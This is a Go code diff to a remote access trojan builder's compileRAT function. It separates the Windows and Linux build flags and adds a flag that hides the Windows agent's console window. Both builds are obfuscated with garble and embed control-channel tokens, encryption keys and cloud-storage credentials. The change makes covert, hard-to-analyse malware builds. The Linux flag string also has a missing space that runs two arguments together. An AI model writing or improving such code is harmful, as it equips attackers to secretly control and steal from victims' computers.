@@ -147,7 +147,7 @@ func compileRAT(tmpDir string, controlChannelName, controlChannelToken, branchPa
 		return err
 	}
 
-	ldflags := fmt.Sprintf("-s -w -X '%[1]s.RawControlChannelName=%[2]s' "+
+	ldflags_windows := fmt.Sprintf("-s -w -H=windowsgui -X '%[1]s.RawControlChannelName=%[2]s' "+
 		"-X '%[1]s.RawControlChannelToken=%[3]s' "+
 		"-X '%[1]s.RawBranchPath=%[4]s' "+
 		"-X '%[1]s.RawEncryptionKeys=%[5]s' "+
@@ -156,11 +156,20 @@ func compileRAT(tmpDir string, controlChannelName, controlChannelToken, branchPa
 		pkgPath, controlChannelName, controlChannelToken, branchPath, string(encryptionKeysJson), cloudStorageName, cloudStorageToken)
 
 	cmdWindows := exec.Command("garble", "-tiny", "-literals", "build",
-		"-ldflags", ldflags,
+		"-ldflags", ldflags_windows,
 		"-o", outputPathWindows,
 		constants.AgentMainFile)
+
+	ldflags_linux := fmt.Sprintf("-s -w -X '%[1]s.RawControlChannelName=%[2]s' "+
+		"-X '%[1]s.RawControlChannelToken=%[3]s' "+
+		"-X '%[1]s.RawBranchPath=%[4]s' "+
+		"-X '%[1]s.RawEncryptionKeys=%[5]s' "+
+		"-X '%[1]s.RawCloudStorageName=%[6]s'"+
+		"-X '%[1]s.RawCloudStorageToken=%[7]s' ",
+		pkgPath, controlChannelName, controlChannelToken, branchPath, string(encryptionKeysJson), cloudStorageName, cloudStorageToken)
+
 	cmdLinux := exec.Command("garble", "-tiny", "-literals", "build",
-		"-ldflags", ldflags,
+		"-ldflags", ldflags_linux,
 		"-o", outputPathLinux,
 		constants.AgentMainFile)
 
